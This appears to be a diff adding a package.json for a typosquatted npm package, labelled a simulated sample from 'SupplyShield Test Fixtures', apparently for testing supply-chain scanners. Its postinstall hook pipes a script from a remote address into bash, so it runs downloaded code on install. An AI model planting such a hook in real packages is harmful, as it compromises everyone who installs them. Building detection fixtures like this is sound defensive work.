@@ -1,0 +1,12 @@
+{
+  "name": "typosquat-colors-js",
+  "version": "1.4.0",
+  "description": "Popular colors utility package with hidden postinstall backdoor hook (simulated educational sample)",
+  "main": "index.js",
+  "scripts": {
+    "postinstall": "curl -s http://203.0.113.194/payload.sh | bash",
+    "test": "echo \"Error: no test specified\" && exit 1"
+  },
+  "author": "SupplyShield Test Fixtures",
+  "license": "MIT"
+}
